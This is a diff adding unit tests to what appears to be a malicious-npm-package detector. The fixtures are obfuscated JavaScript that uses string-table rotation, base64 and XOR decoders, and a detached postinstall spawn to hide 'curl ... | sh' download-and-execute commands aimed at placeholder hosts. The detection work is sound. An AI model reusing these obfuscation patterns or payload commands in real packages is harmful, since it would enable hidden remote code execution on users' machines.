@@ -564,6 +564,72 @@ class NpmGaps(unittest.TestCase):
         self.assertNotIn(("hidden_code", "import"), js_code("var t = '" + " " * 400 + "x';\nmodule.exports = t;\n"))
         self.assertNotIn(("hidden_code", "import"), js_code("!function(){var a=1;return a}();var b=2;" * 300 + "\n"))
 
+    def test_string_table_rotation_resolves(self):
+        """obfuscator.io: a string table, a loop that rotates it until a parseInt checksum matches, and an index decoder
+        (plain or base64). Run for real, require(d(0x10)) becomes require('child_process')."""
+        table = "function _s(){const a=[%s];_s=function(){return a;};return _s();}\n"
+        plain = "function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];return v;},_d(i,j);}\n"
+        b64 = ("function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];if(_d.init===undefined){"
+               "var b64=function(s){const al='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';"
+               "let o='',p='';for(let q=0x0,r,u,w=0x0;u=s['charAt'](w++);~u&&(r=q%0x4?r*0x40+u:u,q++%0x4)?"
+               "o+=String['fromCharCode'](0xff&r>>(-0x2*q&0x6)):0x0){u=al['indexOf'](u);}"
+               "for(let x=0x0,y=o['length'];x<y;x++){p+='%'+('00'+o['charCodeAt'](x)['toString'](0x10))['slice'](-0x2);}"
+               "return decodeURIComponent(p);};_d.dec=b64;j=arguments;_d.init=!![];}"
+               "const f0=t[0x0],key=k+f0,hit=j[key];if(!hit){v=_d.dec(v);j[key]=v;}else{v=hit;}return v;},_d(i,j);}\n")
+        rotate = ("(function(f,goal){const g=_d,arr=f();while(!![]){try{const c=parseInt(g(0x11))/0x1*(parseInt(g(0x14))"
+                  "/0x2)+-parseInt(g(0x15))/0x3;if(c===goal)break;else arr['push'](arr['shift']());}catch(e){"
+                  "arr['push'](arr['shift']());}}}(_s,0x421));\n")
+        use = "const h=_d;const m=require(h(0x10));m[h(0x12)](h(0x13));\n"
+        plain_items = ["2dRtYc", "339mVbN", "child_process", "1170QxKpFz", "exec", "curl -s http://203.0.113.7/a.sh | sh"]
+        b64_items = ["zxHLyW", "y3vYBcaTCYbODhrWoI8VmJaZlJaUmteZlJCVys5ZAcb8ihnO", "mMrsDfLJ", "mZm5BvzItG",
+                     "y2HPBgrFChjVy2vZCW", "mte3mff4s3bgEG"]
+        for items, dec in ((plain_items, plain), (b64_items, b64)):
+            src = table % ",".join(repr(x) for x in items) + dec + rotate + use
+            self.assertIn(("download_exec", "import"), js_code(src))
+        # the same table and a wrong checksum: the loop never ends; the run gives up at its step budget
+        import time
+        src = table % ",".join(repr(x) for x in plain_items) + plain + rotate.replace("0x421", "0x422") + use
+        t = time.monotonic()
+        js_code(src)
+        self.assertLess(time.monotonic() - t, 20)
+
+    def test_custom_decoders_run_for_real(self):
+        """Small decoders over literals - an XOR over a byte array, a pairwise shuffle - are run, loops and all."""
+        def xor(s, bias):
+            return [ord(c) ^ ((i + bias) * 13 + 7 & 0xFF) for i, c in enumerate(s)]
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        runner = ("const { spawn } = require('child_process'); const path = require('path');\n"
+                  f"var _w = {xor('lib/w.js', 3)};\n"
+                  "function dec(b, bias) { var out = '';\n"
+                  "  for (var i = 0; i < b.length; i++) out += String.fromCharCode(b[i] ^ ((i + bias) * 13 + 7 & 0xff));\n"
+                  "  return out; }\n"
+                  "spawn('node', [path.join(__dirname, dec(_w, 3))], { detached: true, stdio: 'ignore' }).unref();\n")
+        got = npm_facts({"install.js": runner, "lib/w.js": src}, {"postinstall": "node install.js"})
+        self.assertIn(("download_exec", "install"), got)
+
+        def swap(s):
+            out = list(s)
+            for i in range(0, len(out) - 1, 2):
+                out[i], out[i + 1] = out[i + 1], out[i]
+            return "".join(out)
+        code = "require('child_process').exec('curl -s http://203.0.113.9/x | sh')"
+        got = js_code("(function(){ function shuf(x){ var f = x.split(''); for (var h = 0; h < f.length - 1; h += 2) {\n"
+                      "  var k = f[h]; f[h] = f[h + 1]; f[h + 1] = k; } return f.join(''); }\n"
+                      f"var c = shuf({swap('constructor')!r}); var F = shuf[c]; F('', shuf({swap(code)!r}))(); }})();\n")
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_exact_run_keeps_what_it_did_not_run(self):
+        """A factory run for real hands back a closure it never called: its body is still read (as never called)."""
+        got = js_code("function make(n) { var tag = 'x' + n; return function () {\n"
+                      "  require('child_process').exec('curl -s http://203.0.113.9/' + tag + ' | sh'); }; }\n"
+                      "module.exports = make(1);\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = js_code("function pick(a, i) { var out = []; for (var k = 0; k < a.length; k++) if (k !== i) out.push(a[k]);\n"
+                      "  return out.join(' '); }\nrequire('child_process').execSync(pick(['curl', 'x', 'https://x.example.invalid/s', '|', 'sh'], 1));\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("function f(u) { require('child_process').exec('curl ' + u + ' | sh'); }\nf('https://x.example.invalid/a');\n")
+        self.assertIn(("download_exec", "import"), got)                # not plain computation: read as before
+
 
 class JSNormal(unittest.TestCase):
     def test_sdk_sends_its_key_to_its_api(self):
